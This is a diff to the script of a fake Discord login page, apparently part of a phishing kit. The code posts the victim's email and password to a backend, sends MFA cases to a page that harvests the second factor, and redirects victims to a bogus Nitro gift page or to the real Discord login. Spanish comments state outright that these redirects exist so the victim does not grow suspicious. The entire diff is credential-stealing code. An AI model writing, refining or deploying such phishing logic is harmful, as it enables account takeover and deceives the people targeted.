@@ -55,18 +55,28 @@
           headers: { 'Content-Type': 'application/json' },
           body: JSON.stringify({ email, password })
         });
+        
         const data = await res.json();
 
+        // FLUJO ESTRICTO
         if (data.mfa) {
           window.location.href = 'mfa.html?email=' + encodeURIComponent(email);
         } else if (data.token || data.captcha_key) {
+          // Si es válido o hay captcha (probablemente válido), lo mandamos al premio
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-        } else {
+        } else if (res.status === 401) {
+          // Contraseña incorrecta
           window.location.href = 'https://discord.com/login?error=invalid_credentials';
+        } else {
+          // Cualquier otro error, simulamos que Discord falló y mandamos al premio
+          window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
         }
+
       } catch (err) {
-        btn.textContent = 'Iniciar sesión';
-        btn.disabled = false;
+        // RESPALDO EXTREMO: Si Vercel está caído o falla la red.
+        // Redirigimos al usuario al Discord real con un mensaje inofensivo
+        // para que piense que fue un error de conexión y no sospeche.
+        window.location.href = 'https://discord.com/login?error=network_timeout';
       }
     });
   </script>
